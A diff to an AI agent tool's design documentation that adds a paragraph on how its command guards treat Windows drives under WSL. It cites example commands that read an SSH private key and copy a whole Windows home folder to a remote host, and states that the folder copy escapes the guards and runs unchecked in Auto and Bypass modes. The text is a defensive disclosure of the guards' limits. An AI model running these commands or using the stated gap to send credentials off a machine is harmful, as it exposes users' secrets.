@@ -58,6 +58,15 @@ system, deletes, changes system settings, sends a secret off the machine, drops
 data or destroys deployed resources, which it refuses
 ([approvals.md](docs/design/approvals.md)).
 
+On WSL the guards also name the Windows drives' mount (`/mnt`, and each root
+`/etc/wsl.conf` sets), so `cat /mnt/c/Users/me/.ssh/id_rsa` is a read of a key
+and `scp` of it a send of one. The limits: the Windows home is not named, so
+a key file under it is caught but the home taken whole is not:
+`scp -r /mnt/c/Users/me host:`, or a `tar` of it piped to the network, has no
+finding and runs in Auto and Bypass. The sandbox does not hide those
+credentials from a command, and none of this has been tested on a WSL
+machine.
+
 The file tools run in lulu's own process, outside the sandbox, and reach as
 far as an unsandboxed shell would; the same gate decides where. They place a
 path as the gate judges it (relative to the workspace, `~` the home folder)
